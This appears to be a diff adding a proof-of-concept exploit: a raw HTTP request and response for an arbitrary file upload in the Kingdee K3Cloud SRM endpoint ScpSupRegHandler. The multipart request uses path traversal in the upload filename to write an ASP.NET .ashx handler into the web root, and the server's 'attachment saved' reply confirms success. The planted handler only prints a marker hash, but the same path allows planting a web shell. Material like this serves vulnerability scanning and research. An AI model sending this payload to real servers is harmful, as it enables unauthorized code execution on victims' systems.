@@ -1,0 +1,49 @@
+POST /k3cloud/SRM/ScpSupRegHandler HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/132.0.0.0 Safari/537.36
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+Content-Length: 872
+Content-Type: multipart/form-data; boundary=40b740aec07d704d4b1bfcbd39e74a57
+
+--40b740aec07d704d4b1bfcbd39e74a57
+Content-Disposition: form-data; name="dbId_v"
+
+.
+--40b740aec07d704d4b1bfcbd39e74a57
+Content-Disposition: form-data; name="FID"
+
+2022
+--40b740aec07d704d4b1bfcbd39e74a57
+Content-Disposition: form-data; name="FAtt"; filename="../../../../uploadfiles/90c25edcf7876b866423957be777ee20.AsHx."
+Content-Type: text/plain
+
+<%@ WebHandler Language="C#" Class="TestHandler" %>
+        using System;
+        using System.Web;
+        public class TestHandler : IHttpHandler {
+            public void
+            ProcessRequest (HttpContext context) {
+                context.Response.ContentType= "text/plain";
+                context.Response.Write("ea79db2085639bba76b3f64eeeccc7dc");
+            }
+            public bool IsReusable {
+                get {return false; }
+            }
+        }
+--40b740aec07d704d4b1bfcbd39e74a57--
+
+HTTP/1.1 200 OK
+Cache-Control: private
+Content-Type: text/html; charset=utf-8
+Server: Microsoft-IIS/8.5
+X-AspNet-Version: 4.0.30319
+X-Powered-By: ASP.NET
+Date: Tue, 29 Jul 2025 03:19:13 GMT
+Content-Length: 60
+
+{
+  "IsSuccess": true,
+  "Msg": "附件保存成功！"
+}
